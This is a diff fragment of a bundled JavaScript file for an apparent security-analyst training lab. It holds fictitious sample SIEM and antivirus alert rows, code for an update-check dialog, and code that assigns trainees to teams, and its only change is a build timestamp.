+A-1006,2026-11-04 09:10:02,Symantec DLP,PCI-DSS: Credit card numbers in email,High,MAIL-01,10.10.20.31,,asantos,Attachment Customer_List.xlsx (214 card numbers) to external gmail.com - blocked
+A-1007,2026-11-04 09:30:47,Darktrace NDR,Beaconing to rare external endpoint,Medium (62%),SALES-PC01,10.10.20.71,203.0.113.99,,Connections every 60s over 18 hours
+A-1008,2026-11-04 10:05:00,Wazuh SIEM,Windows Defender signatures updated,3,DC-01,,,SYSTEM,Security intelligence version 1.421.112.0
+A-1009,2026-11-04 10:12:55,Microsoft Defender Antivirus,PUA:Win32/Presenoker,Low,DEV-PC02,,,rgarcia,Blocked potentially unwanted app installer
+A-1010,2026-11-04 10:40:31,Wazuh SIEM,New user added to Administrators group,12,FILE-01,,,svc_backup,Account "helpdesk2" added to Administrators
 `,Rt=`DEMO BEHAVIOR CARDS - Day 3 demonstration (fictitious data, training only)
 
 DEMO A  Host LIB-PC03: 61 .exe files in the shared folder \\\\FILE-01\\Installers
@@ -1531,7 +1531,7 @@ tr,pre{page-break-inside:avoid}
       ${n?`<p class="note info"><b>Your work is safe.</b> ${y_(r)} Updating reloads the lab: your answers, steps, evidence and notes stay; the terminal screens start fresh.
         Finish the command you are typing first, or press <b>Later</b> and update when you are ready.</p>
       <div class="btnrow"><button class="btn primary" id="up-now">Update now</button><button class="btn quiet" id="up-later">Later</button></div>`:`<div class="btnrow"><button class="btn primary" id="up-ok">OK</button></div>`}
-    </div>`}var E_=class{hooks;remote=null;laterUntil=0;timer;constructor(e){this.hooks=e}start(){if(b_(v_,sessionStorage)===`2026-11-21T15:47:33.602Z`){try{sessionStorage.removeItem(v_)}catch{}setTimeout(()=>this.hooks.toast(`✓ The lab is updated. Your work is all here.`),800)}window.setInterval(()=>void this.check(),h_),window.addEventListener(`focus`,()=>void this.check()),document.addEventListener(`visibilitychange`,()=>{document.visibilityState===`visible`&&this.check()}),document.getElementById(`btn-update`).onclick=()=>this.show(!0),this.check(),this.whatsNewOnStart()}async check(){if(document.visibilityState!==`hidden`)try{let e=await fetch(`version.json?t=${Date.now()}`,{cache:`no-store`});if(!e.ok)return;let t=await e.json();if(!S_(t.version,`2026-11-21T15:47:33.602Z`))return;this.remote=t,document.getElementById(`btn-update`).hidden=!1,this.show(!1)}catch{}}show(e){if(!this.remote)return;let t=document.getElementById(`update-dlg`);t.open||(!e&&(Date.now()<this.laterUntil||this.hooks.busy())?(clearTimeout(this.timer),this.timer=window.setTimeout(()=>this.show(!1),Math.max(5e3,this.laterUntil-Date.now()))):(t.innerHTML=T_(this.remote.notes??[],this.hooks.trainer(),!0,this.hooks.savedText()),t.showModal(),document.getElementById(`up-later`).onclick=()=>{this.laterUntil=Date.now()+g_,t.close()},t.addEventListener(`cancel`,()=>{this.laterUntil=Date.now()+g_},{once:!0}),document.getElementById(`up-now`).onclick=async()=>{let e=document.getElementById(`up-now`);e.disabled=!0,e.textContent=`Saving your work…`,await this.hooks.flush().catch(()=>!1)||(e.textContent=`Saved on this computer · updating…`);let t=this.remote?.notes?.[0]?.id;t&&x_(__,t),x_(v_,this.remote.version,sessionStorage),location.reload()}))}whatsNewOnStart(){let e=m_[0]?.id;if(!e)return;let t=b_(__);if(t===e)return;if(!t&&!this.hooks.returning()){x_(__,e);return}let n=C_(m_,t),r=()=>{if(this.hooks.busy()||document.getElementById(`update-dlg`).open)return void window.setTimeout(r,3e3);x_(__,e),this.whatsNew(n)};window.setTimeout(r,1500)}whatsNew(e=m_.slice(0,5)){let t=document.getElementById(`update-dlg`);t.innerHTML=T_(e,this.hooks.trainer(),!1,``),t.open||t.showModal(),document.getElementById(`up-ok`).onclick=()=>t.close()}};function D_(e,t){return t.filter(e=>e.day>0).reduce((t,n)=>t+Yh(e,n).actsDone.n,0)}var O_=(e,t)=>t.email in e.teams?e.teams[t.email]:t.team??``;function k_(e,t){let n=new Set(t.extra);for(let r of e){let e=O_(t,r);e&&n.add(e)}return[...n].sort((e,t)=>e.localeCompare(t,void 0,{numeric:!0}))}function A_(e,t){return e.filter(e=>e.email in t.teams&&t.teams[e.email]!==(e.team??``)).map(e=>({email:e.email,team:t.teams[e.email]}))}function j_(e,t,n,r){let i=Math.max(1,Math.min(n,e.length||1)),a=r.slice(0,i);for(let e=1;a.length<i;e++)a.includes(`Team ${e}`)||a.push(`Team ${e}`);let o=e.slice().sort((e,n)=>D_(n,t)-D_(e,t)||(e.seat||99)-(n.seat||99)),s={};return o.forEach((e,t)=>{let n=Math.floor(t/i),r=t%i;s[e.email]=a[n%2?i-1-r:r]}),s}function M_(e,t,n){let r=e.trainees,i=k_(r,n),a=A_(r,n).length,o=r=>{let a=O_(n,r),o=r.email in n.teams&&n.teams[r.email]!==(r.team??``),s=Hg(e.presence?.[r.email]);return`<li class="tcard${o?` moved`:``}" draggable="true" data-email="${q(r.email)}">
+    </div>`}var E_=class{hooks;remote=null;laterUntil=0;timer;constructor(e){this.hooks=e}start(){if(b_(v_,sessionStorage)===`2026-12-02T08:57:05.130Z`){try{sessionStorage.removeItem(v_)}catch{}setTimeout(()=>this.hooks.toast(`✓ The lab is updated. Your work is all here.`),800)}window.setInterval(()=>void this.check(),h_),window.addEventListener(`focus`,()=>void this.check()),document.addEventListener(`visibilitychange`,()=>{document.visibilityState===`visible`&&this.check()}),document.getElementById(`btn-update`).onclick=()=>this.show(!0),this.check(),this.whatsNewOnStart()}async check(){if(document.visibilityState!==`hidden`)try{let e=await fetch(`version.json?t=${Date.now()}`,{cache:`no-store`});if(!e.ok)return;let t=await e.json();if(!S_(t.version,`2026-12-02T08:57:05.130Z`))return;this.remote=t,document.getElementById(`btn-update`).hidden=!1,this.show(!1)}catch{}}show(e){if(!this.remote)return;let t=document.getElementById(`update-dlg`);t.open||(!e&&(Date.now()<this.laterUntil||this.hooks.busy())?(clearTimeout(this.timer),this.timer=window.setTimeout(()=>this.show(!1),Math.max(5e3,this.laterUntil-Date.now()))):(t.innerHTML=T_(this.remote.notes??[],this.hooks.trainer(),!0,this.hooks.savedText()),t.showModal(),document.getElementById(`up-later`).onclick=()=>{this.laterUntil=Date.now()+g_,t.close()},t.addEventListener(`cancel`,()=>{this.laterUntil=Date.now()+g_},{once:!0}),document.getElementById(`up-now`).onclick=async()=>{let e=document.getElementById(`up-now`);e.disabled=!0,e.textContent=`Saving your work…`,await this.hooks.flush().catch(()=>!1)||(e.textContent=`Saved on this computer · updating…`);let t=this.remote?.notes?.[0]?.id;t&&x_(__,t),x_(v_,this.remote.version,sessionStorage),location.reload()}))}whatsNewOnStart(){let e=m_[0]?.id;if(!e)return;let t=b_(__);if(t===e)return;if(!t&&!this.hooks.returning()){x_(__,e);return}let n=C_(m_,t),r=()=>{if(this.hooks.busy()||document.getElementById(`update-dlg`).open)return void window.setTimeout(r,3e3);x_(__,e),this.whatsNew(n)};window.setTimeout(r,1500)}whatsNew(e=m_.slice(0,5)){let t=document.getElementById(`update-dlg`);t.innerHTML=T_(e,this.hooks.trainer(),!1,``),t.open||t.showModal(),document.getElementById(`up-ok`).onclick=()=>t.close()}};function D_(e,t){return t.filter(e=>e.day>0).reduce((t,n)=>t+Yh(e,n).actsDone.n,0)}var O_=(e,t)=>t.email in e.teams?e.teams[t.email]:t.team??``;function k_(e,t){let n=new Set(t.extra);for(let r of e){let e=O_(t,r);e&&n.add(e)}return[...n].sort((e,t)=>e.localeCompare(t,void 0,{numeric:!0}))}function A_(e,t){return e.filter(e=>e.email in t.teams&&t.teams[e.email]!==(e.team??``)).map(e=>({email:e.email,team:t.teams[e.email]}))}function j_(e,t,n,r){let i=Math.max(1,Math.min(n,e.length||1)),a=r.slice(0,i);for(let e=1;a.length<i;e++)a.includes(`Team ${e}`)||a.push(`Team ${e}`);let o=e.slice().sort((e,n)=>D_(n,t)-D_(e,t)||(e.seat||99)-(n.seat||99)),s={};return o.forEach((e,t)=>{let n=Math.floor(t/i),r=t%i;s[e.email]=a[n%2?i-1-r:r]}),s}function M_(e,t,n){let r=e.trainees,i=k_(r,n),a=A_(r,n).length,o=r=>{let a=O_(n,r),o=r.email in n.teams&&n.teams[r.email]!==(r.team??``),s=Hg(e.presence?.[r.email]);return`<li class="tcard${o?` moved`:``}" draggable="true" data-email="${q(r.email)}">
       <div class="tc-top"><span class="dot ${s?`on`:``}" title="${s?`Online`:`Offline`}"></span><b>${q(r.name||r.email)}</b></div>
       <div class="small muted">Seat ${String(r.seat||0).padStart(2,`0`)} · ${D_(r,t)} activities done${o?` · <span class="tc-was">was ${q(r.team||`no team`)}</span>`:``}</div>
       <label class="small tc-move">Move to <select data-move="${q(r.email)}" aria-label="Team of ${q(r.name||r.email)}">
